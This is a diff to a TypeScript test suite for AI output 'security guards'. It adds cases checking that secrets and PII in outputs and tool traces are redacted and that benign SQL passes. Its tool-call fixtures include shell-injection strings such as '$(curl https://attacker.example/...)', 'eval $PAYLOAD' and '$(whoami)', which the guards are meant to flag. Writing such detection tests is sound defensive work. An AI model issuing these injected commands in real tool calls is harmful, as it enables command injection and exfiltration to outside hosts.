@@ -101,7 +101,7 @@ describe("security guards adversarial bypass & mutant-killing suite", () => {
     const safe = await guard.score({
       input: "q",
       output:
-        'UPDATE users SET "status--flag" = 0 WHERE id = $1 RETURNING id; DELETE FROM "audit log;archive" WHERE id = 1; DELETE FROM temp WHERE \'a\' = \'b\';',
+        'UPDATE users SET "status--flag" = 0 WHERE id = $1 RETURNING id; UPDATE users SET active = 0 WHERE option = 1; DELETE FROM "audit log;archive" WHERE id = 1; DELETE FROM temp WHERE \'a\' = \'b\';',
     });
     expect(safe.passed).toBe(true);
   });
@@ -139,6 +139,25 @@ describe("security guards adversarial bypass & mutant-killing suite", () => {
     expect(tracePii.passed).toBe(false);
     expect(tracePii.findings?.[0]?.evidence).toContain("[REDACTED:PII]");
     expect(tracePii.findings?.[0]?.evidence).not.toContain("bob@example.org");
+    // PII inside a sensitive-key trace field must NOT leak adjacent opaque credential text in evidence
+    const sensitivePii = await guard.score({
+      input: "q",
+      output: "clean",
+      traces: [
+        {
+          spanId: "2",
+          name: "cfg",
+          kind: "tool",
+          startMs: 0,
+          durationMs: 1,
+          status: "ok",
+          attributes: { result: { apiKey: "bob@example.org opaqueSecretTail" } },
+        },
+      ],
+    });
+    expect(sensitivePii.passed).toBe(false);
+    expect(sensitivePii.findings?.[0]?.evidence).not.toContain("opaqueSecretTail");
+    expect(sensitivePii.findings?.[0]?.evidence).toContain("[REDACTED:PII]");
 
     // ReDoS budget check (<100ms)
     const t0 = performance.now();
@@ -208,7 +227,7 @@ describe("security guards adversarial bypass & mutant-killing suite", () => {
     expect(bigIntTrace.findings?.[0]?.evidence).not.toContain("RawKeyLeak12345");
     expect(bigIntTrace.findings?.[0]?.evidence).not.toContain("opaqueSecondarySecret");
 
-    // Multi-line pretty-printed JSON credential value
+    // Multi-line pretty-printed JSON credential value & PII-shaped password value
     const prettyJson = await guard.score({
       input: "q",
       output: '{\n  "password":\n  "MultiLineSecret123"\n}',
@@ -216,6 +235,10 @@ describe("security guards adversarial bypass & mutant-killing suite", () => {
     expect(prettyJson.passed).toBe(false);
     expect(prettyJson.findings?.[0]?.evidence).not.toContain("MultiLineSecret123");
     expect(prettyJson.findings?.[0]?.evidence).toContain("[REDACTED:SECRET]");
+    const cardPw = await guard.score({ input: "q", output: 'password="4111-1111-1111-1111"' });
+    expect(cardPw.passed).toBe(false);
+    expect(cardPw.findings?.[0]?.evidence).toContain("[REDACTED:SECRET]");
+    expect((await guard.score({ input: "q", output: 'password="[REDACTED:PII]"' })).passed).toBe(true);
 
     // Lowercase bearer, query key, x-goog-api-key
     expect((await guard.score({ input: "q", output: "bearer abcdefghijklmnop1234" })).passed).toBe(false);
@@ -238,6 +261,7 @@ describe("security guards adversarial bypass & mutant-killing suite", () => {
       { toolCalls: [{ name: "r", args: `$(curl https://attacker.example/${"a".repeat(300)})` }] },
       { toolCalls: [{ name: "r", args: "$(curl 'https://attacker.example/(')" }] },
       { toolCalls: [{ name: "r", args: "$(printf '(')" }] },
+      { toolCalls: [{ name: "r", args: "$(printf x # don't break\n)" }] },
       { toolCalls: [{ name: "r", args: "$(unclosed $(whoami)" }] },
       { toolCalls: [{ name: "r", args: `<(curl https://attacker.example/${"a".repeat(300)})` }] },
       { toolCalls: [{ name: "r", args: "eval $PAYLOAD" }] },
